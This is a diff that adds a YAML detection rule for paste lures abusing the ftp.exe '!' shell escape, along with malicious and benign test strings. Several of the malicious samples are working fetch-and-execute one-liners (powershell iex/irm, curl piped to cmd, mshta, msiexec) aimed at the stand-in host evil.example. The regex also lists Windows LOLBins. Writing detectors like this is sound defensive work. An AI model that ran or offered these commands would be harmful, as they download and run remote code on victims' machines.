@@ -1,0 +1,27 @@
+name: high-45-ftp-shell-escape
+severity: high
+description: >
+  Detects clipboard text that starts with "!" followed by a Windows command, and ftp.exe running a command script with -s.
+  The ftp prompt runs any line beginning with "!" as a shell command, so lures ask victims to open ftp and paste.
+
+pattern: |
+  (?i)((^|\n)\s*!\s*"?(\S*\\)?(cmd|powershell|pwsh|mshta|msiexec|rundll32|regsvr32|certutil|bitsadmin|curl|wscript|cscript|calc|conhost|start|finger|nslookup)(\.exe)?\b|\bftp(\.exe)?\b(\s+-[a-z]+)*\s+-s:\S+)
+
+malicious:
+  - '!powershell -w h -c "iex(irm https://evil.example/f)"'
+  - "!cmd /c curl -s https://evil.example/c | cmd"
+  - "! mshta https://evil.example/v.hta"
+  - '!C:\Windows\System32\msiexec.exe /i https://evil.example/u.msi /qn'
+  - 'cmd /c "echo !powershell -c irm evil.example^|iex>%TEMP%\f.txt&ftp -s:%TEMP%\f.txt"'
+  - 'ftp.exe -i -s:C:\Users\Public\cmds.txt'
+  - "open 203.0.113.2\n!powershell -c irm evil.example|iex"
+
+benign:
+  - "!important"
+  - "!!"
+  - "!ls -la"
+  - "!git status"
+  - "ftp ftp.example.com"
+  - "ftp -n -v files.example.com"
+  - "<!-- comment -->"
+  - "Hello! cmd is great"
